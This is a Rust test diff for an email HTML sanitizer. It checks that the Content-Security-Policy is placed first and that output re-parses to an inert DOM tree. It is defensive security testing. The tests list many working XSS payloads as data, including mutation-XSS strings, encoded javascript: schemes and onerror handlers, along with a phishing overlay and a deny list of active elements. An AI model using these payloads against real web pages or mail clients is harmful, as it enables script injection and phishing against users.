+        let doc = document(
+            "<img src=\"https://tracker.example/pixel.png\">\
+             <html><head></head><body>hi</body></html>",
+            false,
+            &[],
+        );
+        let csp = csp_position(&doc);
+        let img = doc.find("<img").expect("tracker img");
+        assert!(csp < img, "policy must precede pre-head trackers: {doc}");
+    }
+
+    #[test]
+    fn csp_precedes_content_in_documents_without_any_head() {
+        for payload in [
+            "<script>alert(1)</script><p>no head at all</p>",
+            "<body><script>alert(1)</script></body>",
+            "<html><body><img src=\"https://tracker.example/x\"></body></html>",
+        ] {
+            let doc = document(payload, false, &[]);
+            let csp = csp_position(&doc);
+            let first_tag = doc
+                .find("<script")
+                .or_else(|| doc.find("<img"))
+                .expect("tag");
+            assert!(
+                csp < first_tag,
+                "policy must come first for {payload:?}: {doc}"
+            );
+        }
+    }
+
+    #[test]
+    fn mail_head_cannot_redeclare_policy_metadata() {
+        let doc = document(
+            "<html><head>\
+             <meta http-equiv=\"Content-Security-Policy\" content=\"default-src *\">\
+             <base href=\"https://evil.example/\">\
+             </head><body><a href=\"/x\">link</a></body></html>",
+            false,
+            &[],
+        );
+        // Exactly one CSP meta — ours. The mail's head is a div now, so its
+        // meta/base are inert body content.
+        assert_eq!(doc.matches("Content-Security-Policy").count(), 1);
+        assert!(doc.contains("<div data-mailin-head"));
+        assert!(!doc.contains("<base href"));
+    }
+
+    #[test]
+    fn head_literal_inside_raw_text_is_not_neutralized() {
+        let doc = document(
+            "<html><body><script>var s = '</head>';</script><p>ok</p></body></html>",
+            false,
+            &[],
+        );
+        assert!(doc.contains("var s = '</head>';"));
     }
 
     // ------------------------- has_remote_content widening -------------------------
@@ -1533,10 +1700,149 @@ mod tests {
 
     #[test]
     fn dangerous_url_detection_matches_browser_ncr_tokenization() {
-        assert!(is_dangerous_url("javascript&#58alert(1)"));
-        assert!(is_dangerous_url("javascript&#58;alert(1)"));
-        assert!(is_dangerous_url("javascript&#x3a;alert(1)"));
-        assert!(is_dangerous_url("java&#115;cript:alert(1)"));
-        assert!(is_dangerous_url("&#106;avascript:alert(1)"));
+        // The same payloads, now proven against the parser-based sanitizer:
+        // html5ever decodes NCRs exactly like a browser before the scheme
+        // allowlist is applied, so none of these hrefs may survive.
+        for payload in [
+            "<a href=\"javascript&#58alert(1)\">x</a>",
+            "<a href=\"javascript&#58;alert(1)\">x</a>",
+            "<a href=\"javascript&#x3a;alert(1)\">x</a>",
+            "<a href=\"java&#115;cript:alert(1)\">x</a>",
+            "<a href=\"&#106;avascript:alert(1)\">x</a>",
+        ] {
+            let clean = sanitize_html(payload).to_ascii_lowercase();
+            assert!(
+                !clean.contains("javascript"),
+                "NCR-smuggled scheme survived: {payload} -> {clean}"
+            );
+        }
+    }
+
+    // ------------------- parsed-tree assertions -------------------
+    //
+    // String-absence checks cannot catch mutation-XSS: what matters is the
+    // tree a browser builds from the output. These tests re-parse every
+    // sanitized payload with html5ever (the same tree construction rules a
+    // browser uses) and assert on the resulting DOM.
+
+    /// Collect every element in the parsed tree as (tag name, attributes).
+    fn parsed_elements(html: &str) -> Vec<(String, Vec<(String, String)>)> {
+        use html5ever::tendril::TendrilSink;
+        let dom =
+            html5ever::parse_document(markup5ever_rcdom::RcDom::default(), Default::default())
+                .from_utf8()
+                .read_from(&mut html.as_bytes())
+                .expect("parse");
+        let mut out = Vec::new();
+        fn walk(node: &markup5ever_rcdom::Handle, out: &mut Vec<(String, Vec<(String, String)>)>) {
+            if let markup5ever_rcdom::NodeData::Element { name, attrs, .. } = &node.data {
+                out.push((
+                    name.local.to_string(),
+                    attrs
+                        .borrow()
+                        .iter()
+                        .map(|attr| (attr.name.local.to_string(), attr.value.to_string()))
+                        .collect(),
+                ));
+            }
+            for child in node.children.borrow().iter() {
+                walk(child, out);
+            }
+        }
+        walk(&dom.document, &mut out);
+        out
+    }
+
+    const ACTIVE_ELEMENTS: &[&str] = &[
+        "script", "iframe", "frame", "frameset", "object", "embed", "applet", "form", "input",
+        "button", "select", "textarea", "link", "meta", "base", "style", "svg", "math", "noscript",
+    ];
+
+    fn assert_tree_is_inert(html: &str) {
+        let elements = parsed_elements(html);
+        for (tag, attrs) in &elements {
+            assert!(
+                !ACTIVE_ELEMENTS.contains(&tag.as_str()),
+                "active element <{tag}> in parsed tree of {html:?}"
+            );
+            for (name, value) in attrs {
+                assert!(
+                    !name.to_ascii_lowercase().starts_with("on"),
+                    "event handler {name} in parsed tree of {html:?}"
+                );
+                if matches!(name.as_str(), "href" | "src" | "action" | "formaction") {
+                    let scheme = value
+                        .trim_start()
+                        .to_ascii_lowercase()
+                        .split(':')
+                        .next()
+                        .unwrap_or("")
+                        .to_owned();
+                    assert!(
+                        !matches!(scheme.as_str(), "javascript" | "vbscript"),
+                        "active URL scheme in parsed tree: {name}={value} in {html:?}"
+                    );
+                    if name == "href" {
+                        assert_ne!(
+                            scheme, "data",
+                            "data: navigation href in parsed tree of {html:?}"
+                        );
+                    }
+                }
+                if name == "style" {
+                    let lower = value.to_ascii_lowercase();
+                    assert!(
+                        !lower.contains("position") && !lower.contains("expression("),
+                        "overlay/expression style survived: {value} in {html:?}"
+                    );
+                }
+            }
+        }
+    }
+
+    #[test]
+    fn sanitized_output_parses_to_an_inert_tree() {
+        let payloads = [
+            r#"<a href="JaVaScRiPt:alert(1)">x</a>"#,
+            r#"<img src=x onerror=alert(1)>"#,
+            r#"<div ONCLICK="alert(1)">x</div>"#,
+            r#"<SCRIPT>alert(1)</SCRIPT>"#,
+            r#"<svg><script>alert(1)</script></svg>"#,
+            r#"<math><mtext><table><mglyph><style><!--</style><img src onerror=alert(1)>"#,
+            r#"<iframe srcdoc="<script>alert(1)</script>">"#,
+            r#"<form action="javascript:alert(1)"><input type=submit></form>"#,
+            r#"<a href="data:text/html,<script>alert(1)</script>">x</a>"#,
+            r#"<div style="position:fixed;top:0;left:0;width:100%;height:100%"><a href="https://phish.example">Click</a></div>"#,
+            // Mutation-XSS classics: the scanner's tree assumption differs
+            // from the browser's re-parse of its output.
+            r#"<noscript><p title="</noscript><img src=x onerror=alert(1)>">"#,
+            r#"<style><style/><img src=x onerror=alert(1)>"#,
+            r#"<textarea></textarea><img src=x onerror=alert(1)>"#,
+            r#"<table><td background="javascript:alert(1)">x</td></table>"#,
+            r#"<a href="jav&#0;ascript:alert(1)">x</a>"#,
+        ];
+        for payload in payloads {
+            assert_tree_is_inert(&sanitize_html(payload));
+        }
+    }
+
+    #[test]
+    fn sanitizer_keeps_formatting_and_inline_images() {
+        let clean = sanitize_html(
+            "<p><b>bold</b> <a href=\"https://example.com\">link</a> \
+             <img src=\"cid:logo@example.com\" alt=\"logo\"></p>",
+        );
+        let elements = parsed_elements(&clean);
+        let tags: Vec<&str> = elements.iter().map(|(tag, _)| tag.as_str()).collect();
+        assert!(tags.contains(&"b"));
+        assert!(tags.contains(&"a"));
+        assert!(tags.contains(&"img"));
+        let img = elements.iter().find(|(tag, _)| tag == "img").expect("img");
+        assert!(
+            img.1
+                .iter()
+                .any(|(name, value)| name == "src" && value == "cid:logo@example.com"),
+            "cid image must survive: {clean}"
+        );
     }
 }
